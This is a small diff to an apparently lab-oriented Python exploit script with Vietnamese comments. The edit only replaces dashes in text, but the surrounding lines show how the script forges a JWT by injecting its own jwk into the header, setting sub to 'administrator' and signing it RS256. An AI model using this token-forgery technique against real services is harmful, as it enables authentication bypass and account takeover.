@@ -176,7 +176,7 @@ def main():
     print(f"Payload: {payload}")
     print(f"Sig    : {signature}")
 
-    # STEP 3: Dựng JWT giả — thêm jwk vào header, đổi sub, ký RS256 bằng key của ta
+    # STEP 3: Dựng JWT giả - thêm jwk vào header, đổi sub, ký RS256 bằng key của ta
     print("\n[*] STEP 3: Dựng JWT với jwk injection + sub='administrator'")
     kid = header.get("kid", "attacker-key")
     forged_header = {
@@ -191,7 +191,7 @@ def main():
     forged_token = exploit_bot.sign_rs256(forged_header, forged_payload)
 
     if not exploit_bot.verify_rs256(forged_token):
-        print("[-] Tự verify thất bại — lỗi ký.")
+        print("[-] Tự verify thất bại - lỗi ký.")
         return
     print(f"[+] Token đã ký & verify OK: {forged_token[:100]}...")
 
